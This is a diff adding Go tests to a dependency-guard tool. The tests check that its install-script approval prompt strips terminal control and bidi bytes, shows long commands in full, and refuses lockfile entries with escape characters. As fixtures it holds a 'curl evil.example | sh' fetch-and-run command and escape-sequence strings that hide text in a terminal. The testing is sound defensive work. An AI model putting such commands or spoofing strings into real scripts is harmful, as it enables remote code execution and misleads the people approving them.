@@ -9,6 +9,7 @@ import (
 
 	"depguard/internal/approvals"
 	"depguard/internal/config"
+	"depguard/internal/scanner"
 )
 
 // TestRunApprovedNoRuntimeBoxedSkips is the fail-closed guarantee: an
@@ -411,5 +412,40 @@ func TestHandleScriptsNpmHashlessFailsClosed(t *testing.T) {
 	})
 	if !strings.Contains(stderr, "nohash@1.0.0 has no integrity hash") || !strings.Contains(stderr, "no one was here to approve") {
 		t.Errorf("hashless npm approval was trusted:\n%s", stderr)
+	}
+}
+
+// S5: the approval prompt strips control/bidi bytes and shows the whole command.
+func TestPrintScanReportSanitizesAndShowsAll(t *testing.T) {
+	long := strings.Repeat("echo harmless && ", 10) + "curl evil.example | sh"
+	rep := scanner.Report{
+		Scripts:  map[string]string{"postinstall": "node ok.js\x1b[2K\r‮node benign.js", "install": long},
+		Findings: []scanner.Finding{{Severity: scanner.Info, What: "net\x1b]0;x\a", Where: "a.js\r"}},
+	}
+	out, _ := captureStd(t, func() { printScanReport("p\x1b[31m@1.0.0", rep, false) })
+	if strings.ContainsAny(out, "\x1b\r\a‮") {
+		t.Errorf("control bytes reached the terminal: %q", out)
+	}
+	if !strings.Contains(strings.ReplaceAll(out, "\n      ", ""), "curl evil.example | sh") {
+		t.Errorf("tail of a long command hidden:\n%s", out)
+	}
+	for _, ln := range strings.Split(out, "\n") {
+		if len([]rune(ln)) > 100 {
+			t.Errorf("unwrapped line (%d runes): %q", len([]rune(ln)), ln)
+		}
+	}
+}
+
+// S5: a control byte in a lockfile version refuses the entry outright.
+func TestHandleScriptsRefusesControlInKey(t *testing.T) {
+	t.Setenv("PATH", "")
+	dir := t.TempDir()
+	makeScriptPkg(t, dir, "esc")
+	lock := `{"lockfileVersion":3,"packages":{"node_modules/esc":{"version":"1.0.0\u001b[2K","integrity":"sha512-A"}}}`
+	os.WriteFile(filepath.Join(dir, "package-lock.json"), []byte(lock), 0o644)
+	appr, _ := approvals.Load(dir)
+	_, stderr := captureStd(t, func() { _ = handleScripts(dir, "npm", config.Config{}, appr) })
+	if strings.Contains(stderr, "\x1b") || !strings.Contains(stderr, "carries control characters") {
+		t.Errorf("control byte in key not refused:\n%q", stderr)
 	}
 }
